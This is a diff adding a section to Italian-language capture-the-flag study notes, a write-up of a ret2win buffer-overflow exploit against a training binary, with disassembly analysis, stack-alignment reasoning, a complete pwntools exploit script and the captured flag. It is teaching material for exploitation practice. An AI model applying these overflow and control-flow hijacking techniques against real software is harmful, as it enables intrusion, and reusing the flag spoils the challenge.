@@ -442,6 +442,42 @@ io.interactive()               # system("/bin/sh") → cat flag
 > [!note] Perché i byte di padding sono proprio quelli
 > Oltre a mettere `IHDR`/`IEND` al posto giusto, i filler (`a`, `b`, `g`, `X`) vanno scelti in modo che la **somma dei byte fino al NUL** resti pari (`check_checksum`). Cambiando un filler cambi la parità: è l'ultima manopola da aggiustare.
 
+### schoolofeconomic (h0rS3_r4c3) · ret2win dietro un gioco, con allineamento scelto dal target
+
+File: `exercices/pwn/schoolofeconomic/h0rS3_r4c3` e `exploit.py`. `checksec`: No PIE, No canary, NX. Ret2win, ma la funzione vittoria `win_race` **non è raggiungibile dal menu** (le opzioni 1/2/3 fanno solo giocare e perdere, con `rand` seminato da `time`). Finisce però con `system("/bin/cat ./flag.txt")`: va raggiunta dirottando il flusso.
+
+**La falla** è in `choose_bet`:
+```asm
+sub rsp, 0x30                 ; buffer a rbp-0x30 (48 byte)
+read(0, rbp-0x30, 0x40)       ; legge 64 byte → overflow
+```
+`read` di **64 byte** in un buffer da **48** → il return address di `choose_bet` è a **offset 56** (`0x30 + 0x08`). `read` legge byte grezzi, quindi i NUL dell'indirizzo non troncano nulla.
+
+**Il cancello.** Per arrivare al `ret` devi prima soddisfare il gioco: `choose_bet` confronta l'inizio del buffer con i 4 nomi (`strncmp` contro `horse_names`: `Thunderstrike`, `Eclipse's Glory`, `Midnight Serenade`, `Swift Silver`) e poi chiede una puntata (`scanf`, 1–100000). Quindi il payload **inizia con un nome valido**, poi padding fino a 56, poi l'indirizzo; la puntata la mandi a parte.
+
+**Il target e l'allineamento.** Qui l'overflow è corto: la `read` di 64 byte lascia spazio per **un solo indirizzo** a offset 56, niente `ret` gadget. La scelta del target risolve da sola l'allineamento di `system` (il solito [[Allineamento dello Stack (movaps)]]):
+
+- saltare all'**entry** di `win_race` crasha: una funzione si aspetta `rsp ≡ 8 (mod 16)` all'ingresso (come dopo una `call`), ma entrandoci via `ret` sei a `rsp ≡ 0`, sfasato di 8 → il suo `system` muore su `movaps`;
+- saltare **direttamente** al punto che prepara e chiama `system` (`0x4018b5`: `lea rdi, "/bin/cat ./flag.txt"; call system`) funziona: il `ret` di `choose_bet` lascia `rsp ≡ 0`, che è **esattamente lo stato giusto prima di una `call`**, quindi `system` parte allineato. In più scavalchi il `choose_bet` annidato e `horse_race` che `win_race` farebbe prima.
+
+```python
+exe = context.binary = ELF("./h0rS3_r4c3")
+p = remote(host, porta)                       # process(...) in locale
+
+p.sendlineafter(b"> ", b"1")                   # menu: scommetti
+payload  = b"Swift Silver"                     # offset 0: nome valido (strncmp)
+payload += b"a"*(56 - len(b"Swift Silver"))    # padding fino a offset 56
+payload += p64(0x4018b5)                        # return → lea rdi=flag; call system
+p.send(payload)                                # read(64): byte grezzi, NIENTE \n (sballa l'offset)
+p.sendline(b"100")                             # puntata valida 1..100000
+p.interactive()                                # /bin/cat ./flag.txt
+# ccit{d0nT_w4sT3_y0uR_t1m3_h3Re!_g0_b4ck_t0_B4LL4rT1_l4_fR35c4}
+```
+
+> [!tip] Due inciampi tipici
+> - **Offset 54 invece di 56**: l'indirizzo finisce 2 byte troppo presto e lo slot vero del return prende byte sbagliati → crash. La distanza buffer→return è `0x38 = 56`.
+> - **`sendline` al posto di `send`** per il nome: `read` legge byte grezzi, il `\n` entra nel buffer e sfasa tutto. Usa `send` con esattamente 64 byte.
+
 ### roppery · Leak del canary + ROP a `execve` su un menu a due primitive
 
 Obiettivo: shell con `execve("/bin/sh", NULL, NULL)` su un binario con **canary** attivo, **NX**, Partial RELRO, **No PIE**, SHSTK/IBT marcati. È la sintesi di tutto il resto della nota: un *leak* per battere il canary + una catena **ROP** con gadget "sporchi" + `/bin/sh` già nel binario.
